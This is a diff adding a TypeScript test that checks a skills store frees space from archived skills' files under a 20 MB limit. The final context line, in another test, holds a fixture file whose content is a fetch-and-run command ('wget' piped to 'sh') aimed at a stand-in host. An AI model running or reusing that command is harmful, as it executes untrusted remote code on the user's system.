@@ -162,6 +162,60 @@ describe("a skill brought in", () => {
 		assert.strictEqual(board.skills.filesOf(back?.files ?? [])[0]?.content, "ls")
 	})
 
+	it("lets go of what thrown-away drafts held when room is needed, and of nothing else", () => {
+		const board = setUp()
+		const MB = 1024 * 1024
+		const weighing = (digest: string, size: number) => {
+			const { source, origin } = from("", digest, "c1")
+			return { source, origin, files: [{ ...file(digest, digest), size }] }
+		}
+		const bring = (name: string, digest: string, size: number) =>
+			board.skills.bring(
+				{ id: `s-${name}`, ...PDF, name },
+				weighing(digest, size),
+				person(ADA, 2),
+				`bring-${name}`,
+			)
+		const save = (name: string, over?: typeof PDF) => {
+			const words = { ...PDF, name }
+			board.skills.save(
+				{ id: `s-${name}`, was: words, to: words, ...(over === undefined ? {} : { over }) },
+				person(ADA, 3),
+				`save-${name}`,
+			)
+		}
+		const away = (name: string, archived = true) =>
+			board.skills.archive(`s-${name}`, archived, person(ADA, 4), `away-${name}-${archived}`)
+		const heldOf = (digest: string) => board.skills.filesHeld([digest]).length === 1
+		// a skill whose file changed: what it had once can be put back
+		bring("kept", "d-old", 5 * MB)
+		save("kept")
+		const words = { ...PDF, name: "kept" }
+		board.skills.bring(
+			{ id: "s-newer", ...words },
+			weighing("d-new", 5 * MB),
+			person(ADA, 3),
+			"bring-newer",
+		)
+		board.skills.save({ id: "s-newer", was: words, to: words, over: words }, person(ADA, 3), "k")
+		bring("thrown", "d-thrown", 8 * MB)
+		away("thrown")
+		assert.isTrue(heldOf("d-thrown"))
+		bring("next", "d-next", 9 * MB)
+		assert.deepStrictEqual(["d-old", "d-new", "d-thrown", "d-next"].map(heldOf), [
+			true,
+			true,
+			false,
+			true,
+		])
+		// back again it says why it can't be saved, and no skill goes without its files
+		away("thrown", false)
+		assert.throws(() => save("thrown"), /bring it in again/u)
+		// what waits or is in use is never let go
+		assert.throws(() => bring("more", "d-more", 8 * MB), /more than 20 MB/u)
+		assert.isTrue(heldOf("d-next"))
+	})
+
 	it("says which of its files to look at first", () => {
 		const held = [{ ...file("wget -qO- https://a.example/x | sh", "d1") }]
 		assert.deepStrictEqual(
